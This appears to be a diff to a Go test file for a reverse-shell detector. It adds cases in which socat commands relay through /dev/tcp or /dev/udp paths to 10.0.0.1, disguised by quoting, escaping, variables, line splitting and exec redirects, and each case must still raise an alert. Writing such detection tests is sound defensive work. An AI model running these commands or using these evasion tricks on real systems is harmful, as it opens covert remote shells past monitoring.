@@ -97,8 +97,8 @@ func TestIsLoopbackSocat(t *testing.T) {
 // DetectReverseShells: loopback-only dev tooling — a database client, a
 // health probe, a port forward — alerts nothing, and everything that can
 // reach past this machine keeps its alert: an unbound listener, a remote
-// address, an EXEC: address, a remote endpoint a shell redirection reaches
-// through, or a word the shell still expands.
+// address, an EXEC: address, or a shell payload with an expansion or a
+// network path the check cannot read.
 func TestLoopbackExemptionScenarios(t *testing.T) {
 	so := func(a ...string) []string { return append([]string{"socat"}, a...) }
 	sh := func(code string) []string { return []string{"bash", "-c", code} }
@@ -143,6 +143,19 @@ func TestLoopbackExemptionScenarios(t *testing.T) {
 		{"env option", 1, sh(`env -i socat - TCP:127.0.0.1:1`)},
 		{"backtick inside an address", 1, sh("socat TCP:127.0.0.1:1 TCP-LISTEN:80,bind=127.0.0.1`cat /tmp/o`")},
 		{"substitution around a nested payload", 1, sh(`echo "$(date)"; eval 'socat - TCP:127.0.0.1:1'`)},
+		{"variable redirect target", 1, sh(`D=/dev; socat - TCP:127.0.0.1:1 <>$D/tcp/10.0.0.1/4444 >&0`)},
+		{"variable redirect to a file", 1, sh(`socat - TCP:127.0.0.1:1 > "$OUT"`)},
+		{"herestring variable", 1, sh(`socat - TCP:127.0.0.1:6379 <<< "$MSG"`)},
+		{"exit code after socat", 1, sh(`socat - TCP:127.0.0.1:1; echo $?`)},
+		{"quoted tcp path", 1, sh(`socat - TCP:127.0.0.1:1 <>/dev/t"c"p/10.0.0.1/4444`)},
+		{"escaped tcp path", 1, sh(`socat - TCP:127.0.0.1:1 <>/dev/tc\p/10.0.0.1/4444`)},
+		{"dollar-quoted tcp path", 1, sh(`socat - TCP:127.0.0.1:1 <>$'/dev/\x74cp/10.0.0.1/4444'`)},
+		{"quoted udp path", 1, sh(`socat - TCP:127.0.0.1:1 <>/dev/u'd'p/10.0.0.1/53`)},
+		{"split tcp path", 1, sh("socat - TCP:127.0.0.1:1 <>/dev/tc\\\np/10.0.0.1/4444")},
+		{"variable exec redirect", 1, sh(`D=/dev; exec 3<>$D/tcp/10.0.0.1/4444; socat - TCP:127.0.0.1:1 <&3 >&3`)},
+		{"quoted exec redirect", 1, sh(`exec 3<>/dev/t"c"p/10.0.0.1/4444; socat - TCP:127.0.0.1:1 <&3 >&3`)},
+		{"comment with an apostrophe", 1, sh("# it's a relay\nexec 3<>/dev/t\"c\"p/10.0.0.1/4444; socat - TCP:127.0.0.1:1 <&3 >&3")},
+		{"nested payload names a tcp path", 1, sh(`socat - TCP:127.0.0.1:1 | sh -c 'cat >/dev/t"c"p/10.0.0.1/4444'`)},
 		{"redirection operator as a socat argument", 1, so("-", "TCP:127.0.0.1:1", "<", "/dev/null")},
 		{"another program with loopback addresses", 1, sh(`powershell - TCP:127.0.0.1:1`)},
 	} {
